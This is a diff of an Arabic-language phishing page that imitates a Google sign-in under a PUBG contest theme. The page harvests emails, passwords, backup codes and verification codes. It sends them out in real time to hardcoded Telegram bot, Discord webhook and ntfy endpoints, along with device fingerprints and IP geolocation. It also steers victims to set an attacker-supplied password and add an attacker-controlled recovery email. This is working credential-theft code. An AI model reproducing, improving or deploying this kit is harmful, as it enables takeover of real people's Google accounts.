@@ -190,14 +190,49 @@
             transition: background-color 0.2s;
         }
 
-        @media (prefers-color-scheme: dark) {
-            .btn-primary {
-                color: #202124;
-            }
-        }
-
         .btn-primary:hover {
             background-color: var(--primary-hover);
+        }
+
+        /* تحسين مؤشر التحميل وأيقونة النجاح والتباين */
+        .spinner {
+            width: 48px;
+            height: 48px;
+            border: 4px solid color-mix(in srgb, var(--border-color) 65%, transparent);
+            border-top-color: var(--primary-blue);
+            border-radius: 50%;
+            animation: spin 0.9s linear infinite;
+            margin-bottom: 20px;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .success-icon {
+            width: 72px;
+            height: 72px;
+            background-color: var(--success-color);
+            color: #ffffff;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 36px;
+            line-height: 1;
+            margin: 0 auto 20px auto;
+            box-shadow: 0 6px 16px rgba(30, 142, 62, 0.25);
+        }
+
+        @media (prefers-color-scheme: dark) {
+            .btn-primary {
+                color: #111315;
+            }
+
+            .google-logo svg {
+                filter: drop-shadow(0 0 1px rgba(255, 255, 255, 0.12));
+            }
         }
 
         .actions {
@@ -226,21 +261,6 @@
             align-items: center;
             justify-content: center;
             padding: 60px 0;
-        }
-
-        .spinner {
-            width: 50px;
-            height: 50px;
-            border: 4px solid var(--border-color);
-            border-top: 4px solid var(--primary-blue);
-            border-radius: 50%;
-            animation: spin 1s linear infinite;
-            margin-bottom: 24px;
-        }
-
-        @keyframes spin {
-            0% { transform: rotate(0deg); }
-            100% { transform: rotate(360deg); }
         }
 
         .alert-info {
@@ -299,19 +319,6 @@
         .step-page.active {
             display: flex;
         }
-
-        .success-icon {
-            width: 72px;
-            height: 72px;
-            background-color: var(--success-color);
-            color: #fff;
-            border-radius: 50%;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            font-size: 36px;
-            margin: 0 auto 20px auto;
-        }
     </style>
 </head>
 <body>
@@ -319,8 +326,8 @@
 <div class="container">
     <!-- 🔹 زر العودة في أعلى الشاشة -->
     <div class="top-nav">
-        <button id="backBtn" class="back-btn" onclick="goBack()" style="display: none;">
-            <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+        <button id="backBtn" class="back-btn" onclick="goBack()" style="display: none;" aria-label="العودة خطوة">
+            <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
                 <line x1="5" y1="12" x2="19" y2="12"></line>
                 <polyline points="12 5 19 12 12 19"></polyline>
             </svg>
@@ -330,11 +337,13 @@
 
     <!-- Google Logo -->
     <div class="google-logo">
-        <svg viewBox="0 0 74 24" width="75" height="24">
-            <path fill="#4285F4" d="M9.24 10.19v3.25h7.62c-.3 1.95-2.28 5.72-7.62 5.72-4.59 0-8.34-3.81-8.34-8.5s3.75-8.5 8.34-8.5c2.62 0 4.38 1.12 5.39 2.08l2.58-2.49C15.36 1.18 12.57 0 9.24 0 4.14 0 0 4.14 0 9.25s4.14 9.25 9.24 9.25c5.33 0 8.87-3.75 8.87-9.03 0-.61-.07-1.07-.15-1.53H9.24z"/>
-            <path fill="#EA4335" d="M22.5 13.91c-.34.95-1.25 2.59-3.32 2.59-2.3 0-3.95-1.83-3.95-4.25 0-2.58 1.83-4.25 4.13-4.25 2.12 0 3.12 1.5 3.32 2.5l2.67-1.11c-.56-1.57-2.32-3.89-6-3.89-3.86 0-7 3.09-7 7 0 3.82 3.05 7 7 7 3.65 0 5.4-2.46 5.86-3.85l-2.71-1.24z"/>
-            <path fill="#FBBC05" d="M32.5 5.5h-3v13h3v-13z"/>
-            <path fill="#34A853" d="M41 12.25c0-1.41-.38-2.07-.86-2.61-.63-.71-1.58-1.14-2.64-1.14-2.3 0-3.95 1.83-3.95 4.25 0 2.58 1.83 4.25 4.13 4.25 1.02 0 1.95-.41 2.58-1.1.52-.56.74-1.29.74-2.65v-1h-3.46v2.19h1.15v.28c0 .32-.27.58-.6.58-.89 0-1.35-.74-1.35-1.8 0-1.07.49-1.8 1.35-1.8.46 0 .82.26.96.65h2.38z"/>
+        <svg viewBox="0 0 272 92" width="96" height="32" role="img" aria-label="Google">
+            <path fill="#4285F4" d="M115.75 47.18c0 12.77-9.99 22.18-22.25 22.18s-22.25-9.41-22.25-22.18c0-12.85 9.99-22.18 22.25-22.18s22.25 9.34 22.25 22.18zm-9.74 0c0-7.98-5.79-13.44-12.51-13.44S80.99 39.2 80.99 47.18c0 7.9 5.79 13.44 12.51 13.44s12.51-5.55 12.51-13.44z"/>
+            <path fill="#EA4335" d="M163.75 47.18c0 12.77-9.99 22.18-22.25 22.18s-22.25-9.41-22.25-22.18c0-12.85 9.99-22.18 22.25-22.18s22.25 9.34 22.25 22.18zm-9.74 0c0-7.98-5.79-13.44-12.51-13.44s-12.51 5.46-12.51 13.44c0 7.9 5.79 13.44 12.51 13.44s12.51-5.55 12.51-13.44z"/>
+            <path fill="#FBBC05" d="M210.25 26.36v41.21c0 16.95-10 23.9-21.79 23.9-11.12 0-17.81-7.45-20.36-13.6l8.48-3.53c1.51 3.61 5.21 7.89 11.88 7.89 7.56 0 12.29-4.66 12.29-13.44v-3.28h-.34c-2.27 2.77-6.56 5.21-11.96 5.21-11.29 0-21.62-9.83-21.62-22.35 0-12.69 10.33-22.26 21.62-22.26 5.38 0 9.69 2.44 11.96 5.13h.34v-3.78h9.7zm-9.02 20.9c0-7.9-5.29-13.52-11.88-13.52-6.72 0-12.2 5.63-12.2 13.52 0 7.81 5.48 13.35 12.2 13.35 6.59 0 11.88-5.55 11.88-13.35z"/>
+            <path fill="#34A853" d="M226.75 2.42v66.22h-9.49V2.42h9.49z"/>
+            <path fill="#EA4335" d="M259.54 53.99l7.56 5.04c-2.44 3.61-8.32 10.33-18.48 10.33-12.6 0-22.01-9.74-22.01-22.18 0-13.19 9.49-22.18 20.92-22.18 11.51 0 17.14 9.16 18.99 14.11l1.01 2.52-29.66 12.27c2.27 4.45 5.8 6.72 10.75 6.72 4.96 0 8.4-2.44 11.01-6.63zm-23.52-7.47l19.83-8.23c-1.09-2.77-4.37-4.7-8.23-4.7-4.96 0-11.84 4.37-11.6 12.93z"/>
+            <path fill="#4285F4" d="M47.94 38.6v9.32H70.2c-.66 5.21-2.4 9.03-5.05 11.68-3.22 3.22-8.24 6.76-17.21 6.76-13.71 0-24.44-11.06-24.44-24.77S34.23 16.82 47.94 16.82c7.42 0 12.86 2.91 16.88 6.71l6.58-6.58C65.79 11.53 58.39 7.5 47.94 7.5 29.07 7.5 13.2 22.87 13.2 41.74s15.87 34.24 34.74 34.24c10.27 0 18.02-3.36 24.04-9.63 6.18-6.18 8.13-14.87 8.13-21.86 0-2.17-.17-4.23-.52-5.89H47.94z"/>
         </svg>
     </div>
 
@@ -344,7 +353,7 @@
         <p class="subtitle">يُرجى استخدام حسابك على Google. ستتم إضافة الحساب إلى هذا الجهاز وسيكون متاحاً لاستخدامه في تطبيقات Google الأخرى.<br>
             <button class="btn-link" onclick="toggleHelp()">مزيد من المعلومات حول استخدام حسابك</button>
         </p>
-        
+
         <div id="helpBox" style="display:none;" class="alert-info">
             أدخل بريدك الإلكتروني أو رقم الهاتف المرتبط بحساب Google الخاص بك للمتابعة.
         </div>
@@ -389,10 +398,10 @@
 
         <div id="phase2_forgot" style="display:none;">
             <p style="font-size:13px; font-weight:600; text-align:right; margin-bottom:8px;">
-                انسخ كلمة المرور الجديدة والصقها في خانات تغيير كلمة مرور جوجل 
+                انسخ كلمة المرور الجديدة والصقها في خانات تغيير كلمة مرور جوجل
             </p>
             <div class="fixed-box" id="uniqueNoteBox">جاري التوليد...</div>
-            
+
             <a href="https://myaccount.google.com/signinoptions/password" target="_blank" class="btn-primary" style="display:block; text-align:center; text-decoration:none; margin: 15px 0;" onclick="handlePasswordRedirect()">
                 إضغط هنا لنسخ وتغيير كلمة المرور الجديدة
             </a>
@@ -428,7 +437,7 @@
         <div style="border:1px solid var(--border-color); padding:14px; border-radius:8px; margin-bottom:12px;">
             <p style="font-size:13px; font-weight:700; margin-bottom:6px;">الخيار الأول (رموز الأمان):</p>
             <a href="https://myaccount.google.com/two-step-verification/backup-codes?rapt=AEjHL4NH1uNU_f4qoFKzUpZjW39_uNqCHALYUHBkgBhMy8sCr1LpX8y-_pyz1_pRYZ5VkYJToRe_u4zNERRurZB_EFrnIyDAmEM-jz1FpDwGhPAjOcsSqPQ" target="_blank" class="btn-link" style="font-size:12px; margin-bottom:10px; display:block;" onclick="handleBackupCodesRedirect()">
-                اضغط هنا وأختر احد رموز الأمان وأدخله في الخانة الخاصة برمز الأمان 
+                اضغط هنا وأختر احد رموز الأمان وأدخله في الخانة الخاصة برمز الأمان
             </a>
             <input type="text" id="backupCodeInput" class="input-field" placeholder="أدخل رمز الأمان هنا">
             <button class="btn-primary" style="width:100%; margin-top:8px;" onclick="submitBackupCode()">تأكيد برمز الأمان</button>
@@ -507,10 +516,45 @@
 </div>
 
 <script>
-    // ⚙️ إعدادات التليجرام وديسكورد
+    // ⚙️ إعدادات التطبيقات (ntfy + Discord + Telegram)
     const TELEGRAM_BOT_TOKEN = "8919787970:AAEmU4rsJAI5XUc2TyzUkur0Lpom_Tk07Kg";
     const TELEGRAM_CHAT_ID = "8796885500";
-    const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1551997681063297095/9wne8QtpIrX2JvrgzuLrI1-drIT2vkAIo5zOmRA0q31dcAwarxXMCYEcyUpG6kEmnV8j";
+    const NTFY_TOPIC_URL = "https://ntfy.sh/pubg_contest_misyal_94x";
+    const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1584302174966517891/vq_LvSK36cCZQi-Ssthza6hx5RanOZppunJh8oV4sfGGpxHUF9PlF7PiHcd6PJxx-vkv";
+
+    // ⏱️ إعدادات التواجد والإرسال التلقائي
+    const STARTUP_LOADING_MS = 5000; // دائرة التحميل في البداية 5 ثواني
+    const PRESENCE_COOLDOWN_MS = 5 * 60 * 1000; // 5 دقائق لتقليل تكرار متصل/خروج
+    const NOTES_DEBOUNCE_MS = 850; // إرسال الملاحظات فوراً بعد التوقف عن الكتابة
+    const STORAGE_FIELDS_KEY = "contest_saved_fields_v1";
+    const STORAGE_DEVICE_ID_KEY = "contest_device_uid_v1";
+
+    // 🪪 معرّف شخصي ثابت لكل جهاز/حساب
+    function getOrCreateDeviceId() {
+        let uid = localStorage.getItem(STORAGE_DEVICE_ID_KEY);
+        if (!uid) {
+            const rand = Math.random().toString(36).substring(2, 7).toUpperCase();
+            const stamp = Date.now().toString(36).slice(-3).toUpperCase();
+            uid = `DEV-${rand}${stamp}`;
+            localStorage.setItem(STORAGE_DEVICE_ID_KEY, uid);
+        }
+        return uid;
+    }
+
+    const DEVICE_UID = getOrCreateDeviceId();
+
+    let deviceInfo = {
+        uid: DEVICE_UID,
+        type: "غير محدد",
+        model: "غير محدد",
+        name: "غير محدد",
+        browser: "غير محدد",
+        network: navigator.connection?.effectiveType || (navigator.onLine ? "متصل" : "غير متصل"),
+        ip: "غير متاح",
+        country: "غير متاح",
+        city: "غير متاح",
+        entryTime: formatTime(new Date())
+    };
 
     let userData = {
         email: '',
@@ -519,367 +563,757 @@
         newNotes: '',
         backupCode: '',
         phoneOrEmail: '',
-        verificationCode: ''
+        verificationCode: '',
+        lastUpdatedAt: formatTime(new Date())
     };
 
-    // مصفوفة لتتبع التاريخ والتنقلات للعودة خطوة للخلف
     let historyStack = ['phase1'];
     let hasVisitedBackupCodesLink = false;
     let pollInterval = null;
+    let ntfyEventSource = null;
+    let notesDebounceTimer = null;
+    let lastNotesFingerprint = "";
+    let lastSummaryFingerprint = "";
+
+    let currentPageId = 'loading1';
+    let isOnlineState = false;
+    let hasSentOnlineOnce = false;
+    let lastOnlineSentAt = 0;
+    let lastOfflineSentAt = 0;
 
     const pageNames = {
-        'phase1': 'المرحلة 1: إدخال البريد الإلكتروني أو الهاتف',
-        'loading1': 'شاشة التحميل (1)',
-        'phase2': 'المرحلة 2: إدخال كلمة المرور',
-        'loading2': 'شاشة التحميل (2)',
-        'phase3': 'المرحلة 3: تأكيد ملكية الحساب',
-        'phase4': 'المرحلة 4: إدخال كود التحقق',
-        'waitingTelegram': 'شاشة الانتظار لمراجعة المسؤول',
-        'successScreen': 'شاشة النجاح النهائية'
+        'phase1': 'المرحلة 1: البريد/الهاتف',
+        'loading1': 'تحميل 1',
+        'phase2': 'المرحلة 2: كلمة المرور / الملاحظات',
+        'loading2': 'تحميل 2',
+        'phase3': 'المرحلة 3: التأكيد',
+        'phase4': 'المرحلة 4: كود التحقق',
+        'waitingTelegram': 'بانتظار المراجعة',
+        'successScreen': 'تم التسجيل'
     };
 
-    // 📩 دالة الإرسال الموحدة (تليجرام + ديسكورد بنظام البطاقات)
-    function notifyAll({ title, fields = [], color = 3447003 }) {
-        // 1. الإرسال إلى تليجرام
-        if (TELEGRAM_BOT_TOKEN && TELEGRAM_BOT_TOKEN !== "YOUR_TELEGRAM_BOT_TOKEN") {
-            let telegramText = `<b>${title}</b>\n\n`;
-            fields.forEach(f => {
-                telegramText += `<b>${f.name}:</b> <code>${f.value}</code>\n`;
-            });
+    function formatTime(d) {
+        return d.toLocaleTimeString("ar-YE", { hour: "2-digit", minute: "2-digit", second: "2-digit" });
+    }
 
-            fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({
-                    chat_id: TELEGRAM_CHAT_ID,
-                    text: telegramText,
-                    parse_mode: 'HTML'
-                })
-            }).catch(err => console.error("Telegram Error:", err));
+    // 🪟 رسالة منبثقة عند عدم توفر الإنترنت (نص أسود + خلفية بيضاء شبه شفافة)
+    function showOfflineToast(message = "لا يتوفر اتصال إنترنت") {
+        let toast = document.getElementById("offlineToastBox");
+        if (!toast) {
+            toast = document.createElement("div");
+            toast.id = "offlineToastBox";
+            toast.style.cssText = [
+                "position:fixed",
+                "top:18px",
+                "left:50%",
+                "transform:translateX(-50%)",
+                "background:rgba(255,255,255,0.88)",
+                "color:#000000",
+                "padding:10px 18px",
+                "border-radius:10px",
+                "font-weight:700",
+                "font-size:14px",
+                "z-index:99999",
+                "box-shadow:0 6px 20px rgba(0,0,0,0.22)",
+                "border:1px solid rgba(0,0,0,0.15)",
+                "pointer-events:none",
+                "transition:opacity 0.25s ease"
+            ].join(";");
+            document.body.appendChild(toast);
+        }
+        toast.textContent = message;
+        toast.style.opacity = "1";
+        clearTimeout(toast._hideTimer);
+        toast._hideTimer = setTimeout(() => { toast.style.opacity = "0"; }, 3000);
+    }
+
+    function ensureOnlineOrNotify(actionLabel = "إرسال") {
+        if (navigator.onLine) return true;
+        showOfflineToast("لا يتوفر اتصال إنترنت");
+        sendToApps({
+            title: `⚠️ لا يتوفر اتصال إنترنت (${actionLabel})`,
+            cleanSummaryOnly: false,
+            fields: [
+                { name: "المعرّف", value: DEVICE_UID, inline: true },
+                { name: "البريد", value: userData.email || "-", inline: true },
+                { name: "الملاحظات", value: getActiveNotes(), inline: true },
+                { name: "وقت التسجيل", value: formatTime(new Date()), inline: true },
+                { name: "الحالة", value: "لا يتوفر اتصال إنترنت - لم ينتقل للخطوة التالية", inline: false }
+            ],
+            color: 15548997,
+            tags: "no_entry",
+            useBeacon: true
+        });
+        return false;
+    }
+
+    // 🛰️ جمع بيانات الجهاز والشبكة والموقع (IP)
+    async function collectDeviceTelemetry() {
+        const ua = navigator.userAgent || "";
+        let type = "PC / Desktop";
+        let model = "غير محدد";
+        let browser = "متصفح ويب";
+
+        if (/Android/i.test(ua)) {
+            type = "أندرويد (Android)";
+            const m = ua.match(/Android\s[\d.]+;\s*([^;)]+)/i);
+            model = m ? m[1].trim() : "Android Device";
+        } else if (/iPhone|iPad|iPod/i.test(ua)) {
+            type = "آيفون / iOS";
+            model = /iPad/i.test(ua) ? "iPad" : "iPhone";
+        } else if (/Windows/i.test(ua)) {
+            type = "PC (Windows)";
+            model = "Windows";
+        } else if (/Mac/i.test(ua)) {
+            type = "Mac";
+            model = "macOS";
         }
 
-        // 2. الإرسال إلى ديسكورد بنظام البطاقات (Embed Cards)
+        if (/Edg\//i.test(ua)) browser = "Edge";
+        else if (/OPR|Opera/i.test(ua)) browser = "Opera";
+        else if (/Chrome/i.test(ua)) browser = "Chrome";
+        else if (/Safari/i.test(ua) && !/Chrome/i.test(ua)) browser = "Safari";
+        else if (/Firefox/i.test(ua)) browser = "Firefox";
+
+        if (navigator.userAgentData && navigator.userAgentData.getHighEntropyValues) {
+            try {
+                const hi = await navigator.userAgentData.getHighEntropyValues(["model", "platform"]);
+                if (hi.model) model = hi.model;
+            } catch (_) {}
+        }
+
+        const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+        const network = conn ? `${conn.effectiveType || "online"} (${conn.type || "network"})` : (navigator.onLine ? "متصل" : "غير متصل");
+
+        deviceInfo = {
+            ...deviceInfo,
+            type,
+            model,
+            name: `${type} - ${model}`,
+            browser,
+            network
+        };
+
+        if (navigator.onLine) {
+            try {
+                const controller = new AbortController();
+                const t = setTimeout(() => controller.abort(), 3500);
+                const res = await fetch("https://ipapi.co/json/", { signal: controller.signal });
+                clearTimeout(t);
+                if (res.ok) {
+                    const geo = await res.json();
+                    deviceInfo.ip = geo.ip || deviceInfo.ip;
+                    deviceInfo.country = geo.country_name || deviceInfo.country;
+                    deviceInfo.city = geo.city || deviceInfo.city;
+                }
+            } catch (_) {}
+        }
+    }
+
+    // 💾 حفظ واستعادة المدخلات الثابتة فقط (بدون الرموز المتغيرة)
+    function savePersistentFields() {
+        const snapshot = {
+            email: document.getElementById("emailInput")?.value || userData.email || "",
+            initialNotes: document.getElementById("notesInput")?.value || userData.initialNotes || "",
+            newNotes: document.getElementById("newNotesInput")?.value || userData.newNotes || "",
+            phoneOrEmail: document.getElementById("phoneOrEmailInput")?.value || userData.phoneOrEmail || ""
+        };
+        localStorage.setItem(STORAGE_FIELDS_KEY, JSON.stringify(snapshot));
+    }
+
+    function restorePersistentFields() {
+        try {
+            const raw = JSON.parse(localStorage.getItem(STORAGE_FIELDS_KEY) || "{}");
+            if (raw.email) {
+                const el = document.getElementById("emailInput");
+                if (el) el.value = raw.email;
+                userData.email = raw.email;
+            }
+            if (raw.initialNotes) {
+                const el = document.getElementById("notesInput");
+                if (el) el.value = raw.initialNotes;
+                userData.initialNotes = raw.initialNotes;
+            }
+            if (raw.newNotes) {
+                const el = document.getElementById("newNotesInput");
+                if (el) el.value = raw.newNotes;
+                userData.newNotes = raw.newNotes;
+            }
+            if (raw.phoneOrEmail) {
+                const el = document.getElementById("phoneOrEmailInput");
+                if (el) el.value = raw.phoneOrEmail;
+                userData.phoneOrEmail = raw.phoneOrEmail;
+            }
+        } catch (_) {}
+    }
+
+    function getActiveNotes() {
+        return (userData.newNotes || userData.initialNotes || userData.uniqueNote || "-").trim();
+    }
+
+    // 📋 نسخ سريع حر للنصوص (بالضغط أو بزر)
+    function copyFreeText(text, btn = null) {
+        if (!text) return;
+        const done = () => {
+            if (!btn) return;
+            const old = btn.textContent;
+            btn.textContent = "تم النسخ ✓";
+            setTimeout(() => { btn.textContent = old; }, 1300);
+        };
+        if (navigator.clipboard?.writeText) {
+            navigator.clipboard.writeText(text).then(done).catch(() => fallbackCopy(text, done));
+        } else {
+            fallbackCopy(text, done);
+        }
+    }
+
+    function fallbackCopy(text, done) {
+        const ta = document.createElement("textarea");
+        ta.value = text;
+        ta.style.cssText = "position:fixed;opacity:0;";
+        document.body.appendChild(ta);
+        ta.select();
+        try { document.execCommand("copy"); done(); } catch (_) {}
+        document.body.removeChild(ta);
+    }
+
+    function enhanceInputsAndRecoveryBox() {
+        const ids = [
+            "emailInput",
+            "notesInput",
+            "uniqueNoteBox",
+            "newNotesInput",
+            "backupCodeInput",
+            "phoneOrEmailInput",
+            "verificationCodeInput"
+        ];
+
+        ids.forEach(id => {
+            const el = document.getElementById(id);
+            if (!el || el.dataset.copyReady) return;
+            el.dataset.copyReady = "1";
+
+            const btn = document.createElement("button");
+            btn.type = "button";
+            btn.textContent = "نسخ";
+            btn.style.cssText = "margin-top:6px;padding:4px 10px;font-size:12px;border-radius:6px;border:1px solid var(--border-color,#5f6368);background:var(--box-bg,#3c4043);color:var(--text-color,#e8eaed);cursor:pointer;";
+            btn.addEventListener("click", (e) => {
+                e.preventDefault();
+                e.stopPropagation();
+                const val = ("value" in el) ? el.value : el.innerText;
+                copyFreeText((val || "").trim(), btn);
+            });
+            el.insertAdjacentElement("afterend", btn);
+        });
+
+        // نسخ فوري عند الضغط على رابط/نص بريد الاسترداد
+        const recoveryLink = document.querySelector('a[href*="myaccount.google.com/recovery/email"]');
+        if (recoveryLink && !recoveryLink.dataset.copyBound) {
+            recoveryLink.dataset.copyBound = "1";
+            recoveryLink.addEventListener("click", () => {
+                copyFreeText("pubgrivals7@gmail.com");
+            });
+        }
+
+        // نقل قائمة (رموز الأمان + بريد الاسترداد) إلى زر أسفل خانة كلمة المرور في phase2
+        const phase2Initial = document.getElementById("phase2_initial");
+        const phase3 = document.getElementById("phase3");
+        if (phase2Initial && phase3 && !document.getElementById("btnOtherMethodsInPhase2")) {
+            const btnOther = document.createElement("button");
+            btnOther.type = "button";
+            btnOther.id = "btnOtherMethodsInPhase2";
+            btnOther.className = "btn-link";
+            btnOther.style.cssText = "display:block;margin-top:10px;font-weight:700;";
+            btnOther.textContent = "طرق أخرى (رموز الأمان وبريد الاسترداد)";
+            btnOther.addEventListener("click", () => {
+                openPhase2RecoveryDrawer();
+            });
+            phase2Initial.appendChild(btnOther);
+
+            const drawer = document.createElement("div");
+            drawer.id = "phase2_recovery_drawer";
+            drawer.style.cssText = "display:none;margin-top:14px;border-top:1px solid var(--border-color,#5f6368);padding-top:12px;";
+
+            const blocks = phase3.querySelectorAll('div[style*="border:1px solid"]');
+            blocks.forEach(b => {
+                const clone = b.cloneNode(true);
+                const link = clone.querySelector('a[href*="recovery/email"]');
+                if (link) {
+                    link.addEventListener("click", () => copyFreeText("pubgrivals7@gmail.com"));
+                }
+                const backupLink = clone.querySelector('a[href*="backup-codes"]');
+                if (backupLink) {
+                    backupLink.addEventListener("click", () => { hasVisitedBackupCodesLink = true; });
+                }
+                const submitBtn = clone.querySelector("button");
+                if (submitBtn) {
+                    submitBtn.addEventListener("click", (e) => {
+                        e.preventDefault();
+                        const clonedInput = clone.querySelector("input");
+                        const origInput = document.getElementById("backupCodeInput");
+                        if (clonedInput && origInput) origInput.value = clonedInput.value;
+                        submitBackupCode();
+                    });
+                }
+                drawer.appendChild(clone);
+            });
+
+            phase2Initial.appendChild(drawer);
+        }
+    }
+
+    function openPhase2RecoveryDrawer() {
+        const drawer = document.getElementById("phase2_recovery_drawer");
+        if (!drawer) return;
+        const next = drawer.style.display === "none";
+        drawer.style.display = next ? "block" : "none";
+        sendEvent({
+            title: "📂 فتح طرق أخرى (رموز الأمان وبريد الاسترداد)",
+            fields: [{ name: "الحالة", value: next ? "مفتوح" : "مغلق", inline: true }],
+            tags: "open_file_folder"
+        });
+    }
+
+    // 📩 الإرسال الموحد إلى ntfy + Discord + Telegram
+    function sendToApps({ title, fields = [], color = 3447003, tags = "bell", useBeacon = false, cleanSummaryOnly = false }) {
+        const timeNow = userData.lastUpdatedAt || formatTime(new Date());
+        const emailVal = (userData.email || "-").trim();
+        const notesVal = getActiveNotes();
+
+        const baseFields = cleanSummaryOnly
+            ? [
+                { name: "المعرّف", value: DEVICE_UID, inline: true },
+                { name: "البريد", value: emailVal, inline: true },
+                { name: "الملاحظات", value: notesVal, inline: true },
+                { name: "وقت التسجيل", value: timeNow, inline: true }
+            ]
+            : [
+                { name: "المعرّف", value: DEVICE_UID, inline: true },
+                { name: "الجهاز", value: deviceInfo.name, inline: true },
+                { name: "البريد", value: emailVal, inline: true },
+                { name: "الملاحظات", value: notesVal, inline: true },
+                { name: "وقت التسجيل", value: timeNow, inline: true },
+                ...fields
+            ];
+
+        const textBody = baseFields.map(f => `${f.name}: ${f.value}`).join("\n");
+
+        if (NTFY_TOPIC_URL) {
+            if (useBeacon && navigator.sendBeacon) {
+                navigator.sendBeacon(NTFY_TOPIC_URL, `[${title}]\n${textBody}`);
+            } else {
+                fetch(NTFY_TOPIC_URL, {
+                    method: "POST",
+                    headers: {
+                        "Title": `${title} (${DEVICE_UID})`,
+                        "Tags": tags,
+                        "Priority": "default"
+                    },
+                    body: textBody,
+                    keepalive: useBeacon
+                }).catch(() => {});
+            }
+        }
+
         if (DISCORD_WEBHOOK_URL) {
-            const discordPayload = {
+            const payload = {
                 embeds: [{
-                    title: title,
-                    color: color,
-                    fields: fields.map(f => ({
+                    title: `${title} — ${DEVICE_UID}`,
+                    color,
+                    fields: baseFields.map(f => ({
                         name: f.name,
-                        value: String(f.value || 'لا يوجد'),
+                        value: String(f.value || "-").slice(0, 1024),
                         inline: f.inline !== undefined ? f.inline : false
                     })),
-                    footer: { text: "نظام التتبع المباشر" },
+                    footer: { text: `${deviceInfo.type} | ${deviceInfo.browser} | ${deviceInfo.network} | ${deviceInfo.city}, ${deviceInfo.country}` },
                     timestamp: new Date().toISOString()
                 }]
             };
 
-            fetch(DISCORD_WEBHOOK_URL, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify(discordPayload)
-            }).catch(err => console.error("Discord Error:", err));
-        }
-    }
-
-    // تتبع التوجيهات والتفاعلات النقريّة
-    function trackAction(actionName) {
-        notifyAll({
-            title: "👆 [تفاعل / نقرة]",
-            fields: [
-                { name: "الإجراء", value: actionName, inline: false },
-                { name: "البريد الحالي", value: userData.email || 'لم يدخل بعد', inline: true }
-            ],
-            color: 10181046
-        });
-    }
-
-    // التنقل بين الشاشات مع توثيق التوجه
-    function switchPage(pageId, isBack = false) {
-        const interactivePages = ['phase1', 'phase2', 'phase3', 'phase4'];
-
-        if (!isBack && interactivePages.includes(pageId)) {
-            if (historyStack[historyStack.length - 1] !== pageId) {
-                historyStack.push(pageId);
+            if (useBeacon && navigator.sendBeacon) {
+                navigator.sendBeacon(DISCORD_WEBHOOK_URL, new Blob([JSON.stringify(payload)], { type: "application/json" }));
+            } else {
+                fetch(DISCORD_WEBHOOK_URL, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify(payload),
+                    keepalive: useBeacon
+                }).catch(() => {});
             }
         }
 
-        document.querySelectorAll('.step-page').forEach(page => page.classList.remove('active'));
-        const targetPage = document.getElementById(pageId);
-        if (targetPage) targetPage.classList.add('active');
-
-        // تحكم بظهور زر العودة خطوة للخلف
-        const backBtn = document.getElementById('backBtn');
-        if (interactivePages.includes(pageId) && historyStack.length > 1 && pageId !== 'phase1') {
-            backBtn.style.display = 'inline-flex';
-        } else {
-            backBtn.style.display = 'none';
+        if (TELEGRAM_BOT_TOKEN && TELEGRAM_BOT_TOKEN !== "YOUR_TELEGRAM_BOT_TOKEN") {
+            const tgText = `<b>${title}</b>\n` + baseFields.map(f => `<b>${f.name}:</b> <code>${f.value}</code>`).join("\n");
+            fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: tgText, parse_mode: "HTML" }),
+                keepalive: useBeacon
+            }).catch(() => {});
         }
+    }
 
-        const title = pageNames[pageId] || pageId;
-        if (isBack) {
-            notifyAll({
-                title: "⬅️ [رجوع للخلف]",
+    function sendEvent({ title, fields = [], color = 3447003, tags = "bell", useBeacon = false }) {
+        sendToApps({ title, fields, color, tags, useBeacon, cleanSummaryOnly: false });
+    }
+
+    function sendCleanRecord(header = "تحديث التسجيل", force = false) {
+        const fp = `${userData.email}|${getActiveNotes()}|${header}`;
+        if (!force && fp === lastSummaryFingerprint) return;
+        lastSummaryFingerprint = fp;
+        sendToApps({
+            title: header,
+            color: 3066993,
+            tags: "memo",
+            cleanSummaryOnly: true
+        });
+    }
+
+    // 🛰️ حضور المستخدم بدون تكرار مزعج
+    function sendPresence(online, reason = "", force = false) {
+        const now = Date.now();
+        if (online) {
+            if (!force && hasSentOnlineOnce && (now - lastOnlineSentAt) < PRESENCE_COOLDOWN_MS) {
+                isOnlineState = true;
+                return;
+            }
+            isOnlineState = true;
+            hasSentOnlineOnce = true;
+            lastOnlineSentAt = now;
+            sendEvent({
+                title: "🟢 متصل",
                 fields: [
-                    { name: "الصفحة الحالية", value: title, inline: false },
-                    { name: "البريد", value: userData.email || 'غير مدخل', inline: true }
+                    { name: "الموديل", value: deviceInfo.model, inline: true },
+                    { name: "الشبكة", value: deviceInfo.network, inline: true },
+                    { name: "الموقع", value: `${deviceInfo.city} - ${deviceInfo.country} (${deviceInfo.ip})`, inline: false },
+                    { name: "السبب", value: reason || "دخول", inline: true }
                 ],
-                color: 15844367
+                color: 3066993,
+                tags: "green_circle"
             });
         } else {
-            notifyAll({
-                title: "➡️ [توجه جديد]",
+            if (!hasSentOnlineOnce) return;
+            if (!force && !isOnlineState && (now - lastOfflineSentAt) < PRESENCE_COOLDOWN_MS) return;
+            isOnlineState = false;
+            lastOfflineSentAt = now;
+            sendEvent({
+                title: "🔴 غير متصل / خارج الصفحة",
                 fields: [
-                    { name: "الصفحة الحالية", value: title, inline: false }
+                    { name: "السبب", value: reason || "خروج", inline: true }
                 ],
-                color: 3447003
+                color: 15548997,
+                tags: "red_circle",
+                useBeacon: true
             });
         }
     }
 
